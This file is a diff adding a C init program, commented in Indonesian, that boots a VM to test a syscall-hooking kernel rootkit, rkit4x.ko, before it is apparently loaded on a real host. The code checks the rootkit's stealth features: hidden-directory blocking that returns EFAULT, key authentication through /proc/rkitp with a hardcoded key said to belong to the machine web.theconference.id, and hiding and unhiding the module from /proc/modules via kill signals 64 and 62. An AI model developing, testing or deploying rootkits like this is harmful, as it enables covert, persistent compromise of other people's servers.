@@ -1,0 +1,202 @@
+/*
+ * init.c — init minimal untuk TES VM rootkit (qemu -kernel/-initrd, rdinit=/init).
+ *
+ * Tujuan: membuktikan rkit4x.ko AMAN dimuat di kernel identik dengan host
+ * (4.18 el8) TANPA menyentuh host. Kalau module bikin panic, yang mati
+ * hanya VM ini.
+ *
+ * Fakta desain protect_418.c (diverifikasi dari source + bukti VM run 1):
+ *   - blokir = argumen path diganti pointer kernel "" -> strncpy_from_user
+ *     gagal -> errno EFAULT (14) (stealth), BUKAN EPERM/ENOENT
+ *   - mkdir TIDAK di-hook -> /.rtkit bisa dibuat siapa pun
+ *   - open/unlink/chdir/rename di-hook -> tanpa auth: operasi gagal EFAULT
+ *     padahal target ada -> itulah pembeda yang dipakai tes ini
+ *
+ * Urutan tes (output ke console serial):
+ *   1. finit_module /rkit4x.ko         -> load sukses?
+ *   2. baca /dev/kmsg (pesan l4x)      -> init module jalan?
+ *   3. mkdir /.rtkit                    -> sukses (tak di-hook)
+ *   4. open /.rtkit/f O_CREAT TANPA auth-> EFAULT = DIBLOKIR (dir ada!)
+ *   5. chdir /.rtkit TANPA auth         -> EFAULT = DIBLOKIR
+ *   6. auth: tulis "key <hex32>" /proc/rkitp
+ *   7. open /.rtkit/f O_CREAT DENGAN auth -> fd>=0 = LOLOS
+ *   8. unlink /.rtkit/f DENGAN auth      -> rc=0 = LOLOS (file terhapus)
+ *   9. kill -s 64 1 (modhide)           -> hilang dari /proc/modules
+ *  10. kill -s 62 1 (modshow)           -> muncul lagi
+ *  11. delete_module rkit4x             -> rmmod bersih
+ *  12. VMTEST_RESULT=PASS/FAIL lalu poweroff VM
+ *
+ * Build: gcc -static -o init init.c
+ */
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <stdio.h>
+#include <string.h>
+#include <sys/mount.h>
+#include <sys/reboot.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <unistd.h>
+
+#define KEY "key cb4b8e20a60d37642b4a1b77d8efac8e"  /* key mesin web.theconference.id */
+
+static int g_fail;
+
+static void wfile(const char *p, const char *s)
+{
+	int f = open(p, O_WRONLY);
+
+	if (f >= 0) {
+		(void)!write(f, s, strlen(s));
+		close(f);
+	}
+}
+
+static int rfile(const char *p, char *b, int n)
+{
+	int f = open(p, O_RDONLY), r;
+
+	if (f < 0)
+		return -1;
+	r = read(f, b, n - 1);
+	close(f);
+	if (r < 0)
+		r = 0;
+	b[r] = '\0';
+	return r;
+}
+
+static void check(const char *name, int ok)
+{
+	printf("CHECK %-30s %s\n", name, ok ? "OK" : "FAIL");
+	if (!ok)
+		g_fail++;
+}
+
+static void dump_kmsg(void)
+{
+	char b[4096];
+	int f = open("/dev/kmsg", O_RDONLY | O_NONBLOCK);
+	int n;
+
+	if (f < 0) {
+		printf("kmsg: tak terbuka\n");
+		return;
+	}
+	while ((n = read(f, b, sizeof(b) - 1)) > 0) {
+		b[n] = '\0';
+		if (strstr(b, "l4x") || strstr(b, "rkit") || strstr(b, "pc:") ||
+		    strstr(b, "sys_call"))
+			printf("KMSG %s", b);
+	}
+	close(f);
+}
+
+int main(void)
+{
+	char buf[8192];
+	long rc;
+	int fd, e;
+
+	setvbuf(stdout, NULL, _IONBF, 0);
+
+	/* lingkungan minimal */
+	mount("devtmpfs", "/dev", "devtmpfs", 0, NULL);
+	mount("proc", "/proc", "proc", 0, NULL);
+	mount("sysfs", "/sys", "sysfs", 0, NULL);
+
+	rfile("/proc/sys/kernel/osrelease", buf, sizeof(buf));
+	printf("VMTEST_START kernel=%s", buf);
+
+	/* 1. load module */
+	fd = open("/rkit4x.ko", O_RDONLY);
+	if (fd < 0) {
+		printf("FATAL: /rkit4x.ko tak ada di initramfs\n");
+		g_fail++;
+		goto out;
+	}
+	errno = 0;
+	rc = syscall(__NR_finit_module, fd, "", 0);
+	e = errno;
+	close(fd);
+	printf("LOAD rc=%ld errno=%d (%s)\n", rc, e, rc ? strerror(e) : "ok");
+	check("load_module", rc == 0);
+	if (rc != 0)
+		goto out;
+
+	/* 2. pesan init module + visibilitas awal */
+	dump_kmsg();
+	rfile("/proc/modules", buf, sizeof(buf));
+	check("visible_in_proc_modules", strstr(buf, "rkit4x") != NULL);
+
+	/* 3. mkdir /.rtkit — tak di-hook, harus sukses */
+	errno = 0;
+	rc = mkdir("/.rtkit", 0700);
+	printf("MKDIR rc=%ld errno=%d\n", rc, rc ? errno : 0);
+	check("mkdir_rtkit", rc == 0);
+
+	/* 4. open O_CREAT TANPA auth — dir ADA, jadi kalau lolos pasti fd>=0;
+	 *    ENOENT = path diganti "" oleh hook = DIBLOKIR */
+	errno = 0;
+	fd = open("/.rtkit/f", O_CREAT | O_WRONLY, 0600);
+	e = errno;
+	printf("OPEN_noauth fd=%d errno=%d\n", fd, e);
+	check("block_open_noauth", fd < 0 && (e == EFAULT || e == ENOENT));
+	if (fd >= 0)
+		close(fd);
+
+	/* 5. chdir TANPA auth — dir ADA; ENOENT = DIBLOKIR */
+	errno = 0;
+	rc = chdir("/.rtkit");
+	e = errno;
+	printf("CHDIR_noauth rc=%ld errno=%d\n", rc, e);
+	check("block_chdir_noauth", rc < 0 && (e == EFAULT || e == ENOENT));
+	if (rc == 0)
+		chdir("/");
+
+	/* 6. auth */
+	wfile("/proc/rkitp", KEY);
+
+	/* 7. open O_CREAT DENGAN auth -> LOLOS (fd >= 0) */
+	errno = 0;
+	fd = open("/.rtkit/f", O_CREAT | O_WRONLY, 0600);
+	e = errno;
+	printf("OPEN_auth fd=%d errno=%d\n", fd, e);
+	check("pass_open_auth", fd >= 0);
+
+	/* 8. unlink DENGAN auth -> rc=0 (file dibuat di langkah 7) */
+	if (fd >= 0)
+		close(fd);
+	errno = 0;
+	rc = unlink("/.rtkit/f");
+	e = errno;
+	printf("UNLINK_auth rc=%ld errno=%d\n", rc, e);
+	check("pass_unlink_auth", rc == 0);
+
+	/* 9. modhide: kill -s 64 1 -> hilang dari /proc/modules */
+	rc = kill(1, 64);
+	printf("MODHIDE kill rc=%ld\n", rc);
+	rfile("/proc/modules", buf, sizeof(buf));
+	check("hide_module", strstr(buf, "rkit4x") == NULL);
+
+	/* 10. modshow: kill -s 62 1 -> muncul lagi */
+	rc = kill(1, 62);
+	printf("MODSHOW kill rc=%ld\n", rc);
+	rfile("/proc/modules", buf, sizeof(buf));
+	check("show_module", strstr(buf, "rkit4x") != NULL);
+
+	/* 11. rmmod bersih (sys_call_table harus dipulihkan) */
+	errno = 0;
+	rc = syscall(__NR_delete_module, "rkit4x", 0);
+	e = errno;
+	printf("RMMOD rc=%ld errno=%d (%s)\n", rc, e, rc ? strerror(e) : "ok");
+	check("rmmod_clean", rc == 0);
+
+out:
+	printf("VMTEST_RESULT=%s fail=%d\n", g_fail ? "FAIL" : "PASS", g_fail);
+	sync();
+	reboot(RB_POWER_OFF);
+	for (;;)
+		pause();
+}
